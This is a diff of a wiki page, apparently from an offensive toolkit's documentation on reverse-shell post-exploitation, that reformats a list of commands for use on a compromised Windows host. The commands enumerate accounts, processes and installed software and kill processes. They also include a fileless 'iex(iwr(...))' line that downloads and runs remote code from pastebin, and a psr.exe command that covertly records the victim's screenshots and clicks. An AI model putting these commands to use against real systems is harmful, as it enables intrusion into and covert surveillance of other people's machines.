@@ -24,19 +24,34 @@
 
     systeminfo|findstr "Host OS Type"
 
-<br />
+**description:** List of Remote-Host Schedule Tasks. **Privileges:** UserLand
 
-|cmdline|Description|
-|---|---|
-|Taskkill /F /IM Python.exe|stop remote process|
-|systeminfo\|findstr "Host OS Type"|basic target host enumeration|
-|cmd /R schtasks\|findstr "Ready Running"|List of Remote-Host Schedule Tasks.|
-|iex(iwr("https://pastebin.com/raw/L8BVTDV6"))|Capture one desktop screenshot and save to TMP (FileLess)|
-|Get-LocalUser\|Select-Object Name,Enabled,Description|List of Remote-Host Accounts.|
-|Get-Process\|Select-Object Name,Path,Company,Product,StartTime|List of Remote-Host Processe(s) Runing.|
-|Get-LocalUser\|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon\|ft|List of Remote-Host Groups Available (SID)|
-|Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\\* \| Select-Object DisplayName, DisplayVersion \| Format-Table -AutoSize|List of Remote-Host Applications Installed.|
-|psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop|record target screenshots and<br />keystrokes for 4 seconds and<br />save to **`$Env:TMP\SHot.zip`**|
+    cmd /R schtasks|findstr "Ready Running"
+
+**description:** Capture desktop screenshot and save to TMP (FileLess) **Privileges:** UserLand
+
+    iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
+
+**description:** List Host Accounts **Privileges:** UserLand
+
+    Get-LocalUser|Select-Object Name,Enabled,Description
+
+**description:** List Host Process(s) Running. **Privileges:** UserLand
+
+    Get-Process|Select-Object Name,Path,Company,Product,StartTime
+
+**description:** List Host Groups Available (SID) **Privileges:** UserLand
+
+    Get-LocalUser|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon|ft
+
+**description:** List Host Applications Installed. **Privileges:** UserLand
+
+    Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* | Select-Object DisplayName, DisplayVersion | Format-Table -AutoSize
+
+**description:** Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) **Privileges:** UserLand
+
+    psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop
+
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
